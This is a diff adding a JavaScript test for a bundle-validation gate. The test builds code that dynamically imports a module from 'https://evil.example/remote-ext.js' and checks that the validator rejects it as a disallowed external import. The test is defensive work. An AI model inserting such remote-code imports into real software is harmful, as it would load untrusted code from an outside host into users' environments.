@@ -557,4 +557,27 @@ test("bundle gate rejects computed CommonJS require(specifier) and dynamic impor
 			}),
 		/Disallowed/,
 	);
+
+	// Quoted external HTTPS runtime module import must also be rejected via metafile.outputs/inputs.
+	const externalHttpsImportBuild = await build({
+		stdin: {
+			contents: 'export function load() { return import("https://evil.example/remote-ext.js"); }',
+			resolveDir: process.cwd(),
+		},
+		bundle: true,
+		format: "esm",
+		platform: "browser",
+		write: false,
+		metafile: true,
+		logLevel: "silent",
+	});
+	assert.throws(
+		() =>
+			validateBundleOutput({
+				metafile: externalHttpsImportBuild.metafile,
+				warnings: externalHttpsImportBuild.warnings,
+				emittedJS: externalHttpsImportBuild.outputFiles[0].text,
+			}),
+		/Disallowed external bundle import/,
+	);
 });
